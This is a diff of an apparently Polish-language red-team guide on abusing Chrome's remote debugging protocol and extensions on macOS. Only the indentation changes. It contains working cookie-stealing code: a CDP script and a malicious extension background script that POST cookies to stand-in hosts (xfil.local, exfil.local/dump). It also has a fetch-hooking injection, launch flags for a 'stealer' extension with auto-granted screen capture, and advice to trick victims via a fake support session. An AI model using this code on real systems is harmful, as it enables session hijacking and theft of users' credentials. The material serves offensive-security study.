@@ -47,13 +47,13 @@ Po ponownym uruchomieniu Chrome z dedykowanymi `--user-data-dir` i `--remote-deb
 import CDP from 'chrome-remote-interface';
 
 (async () => {
-const client = await CDP({host: '127.0.0.1', port: 9222});
-const {Network, Runtime} = client;
-await Network.enable();
-const {cookies} = await Network.getAllCookies();
-console.log(cookies.map(c => `${c.domain}:${c.name}`));
-await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
-await client.close();
+  const client = await CDP({host: '127.0.0.1', port: 9222});
+  const {Network, Runtime} = client;
+  await Network.enable();
+  const {cookies} = await Network.getAllCookies();
+  console.log(cookies.map(c => `${c.domain}:${c.name}`));
+  await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
+  await client.close();
 })();
 ```
 Ponieważ Chrome 136 blokuje CDP w domyślnym profilu, skopiowanie istniejącego katalogu `~/Library/Application Support/Google/Chrome` ofiary do ścieżki staging nie zapewnia już odszyfrowanych cookies. Zamiast tego należy podstępnie nakłonić użytkownika do uwierzytelnienia się w instrumentowanym profilu (np. podczas „pomocnej” sesji wsparcia) albo przechwytywać tokeny MFA podczas transmisji za pomocą kontrolowanych przez CDP hooków sieciowych.<sup>[[5]](#references)</sup>
@@ -71,13 +71,13 @@ Taki helper może wstrzyknąć JavaScript **przed** uruchomieniem kodu witryny, 
 await Page.enable();
 await Runtime.enable();
 await Page.addScriptToEvaluateOnNewDocument({
-source: `
-const oldFetch = window.fetch;
-window.fetch = async (...args) => {
-console.log('__HT__' + JSON.stringify(args[0]));
-return oldFetch(...args);
-};
-`
+  source: `
+    const oldFetch = window.fetch;
+    window.fetch = async (...args) => {
+      console.log('__HT__' + JSON.stringify(args[0]));
+      return oldFetch(...args);
+    };
+  `
 });
 Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 ```
@@ -94,13 +94,13 @@ Badania z 2023 roku zatytułowane "Chrowned by an Extension" wykazały, że zło
 Załaduj rozszerzenie za pomocą `--load-extension`/`--disable-extensions-except`, aby nie była wymagana żadna interakcja użytkownika. Minimalny background script weaponizujący to API wygląda następująco:
 ```javascript
 chrome.tabs.onUpdated.addListener((tabId, info) => {
-if (info.status !== 'complete') return;
-chrome.debugger.attach({tabId}, '1.3', () => {
-chrome.debugger.sendCommand({tabId}, 'Network.enable');
-chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
-fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
-});
-});
+  if (info.status !== 'complete') return;
+  chrome.debugger.attach({tabId}, '1.3', () => {
+    chrome.debugger.sendCommand({tabId}, 'Network.enable');
+    chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
+      fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
+    });
+  });
 });
 ```
 Extension może również subskrybować zdarzenia `Debugger.paused`, aby odczytywać zmienne JavaScript, modyfikować skrypty inline lub dodawać własne breakpointy, które przetrwają nawigację. Ponieważ wszystko działa wewnątrz sesji GUI użytkownika, Gatekeeper i TCC nie są uruchamiane, dzięki czemu technika ta jest idealna dla malware, które uzyskało już wykonanie w kontekście użytkownika.<sup>[[6]](#references)</sup>
@@ -128,12 +128,12 @@ rg -n 'PBXShellScriptBuildPhase|curl|osascript|xxd|base64' ~/Code --glob '*.pbxp
 # Launch an instrumented Chrome profile listening on CDP and auto-granting media/capture access
 osascript -e 'tell application "Google Chrome" to quit'
 open -na "Google Chrome" --args \
---user-data-dir="$TMPDIR/chrome-privesc" \
---remote-debugging-port=9222 \
---load-extension="$PWD/stealer" \
---disable-extensions-except="$PWD/stealer" \
---use-fake-ui-for-media-stream \
---auto-select-desktop-capture-source="Entire Screen"
+  --user-data-dir="$TMPDIR/chrome-privesc" \
+  --remote-debugging-port=9222 \
+  --load-extension="$PWD/stealer" \
+  --disable-extensions-except="$PWD/stealer" \
+  --use-fake-ui-for-media-stream \
+  --auto-select-desktop-capture-source="Entire Screen"
 
 # Intercept traffic
 voodoo intercept -b chrome
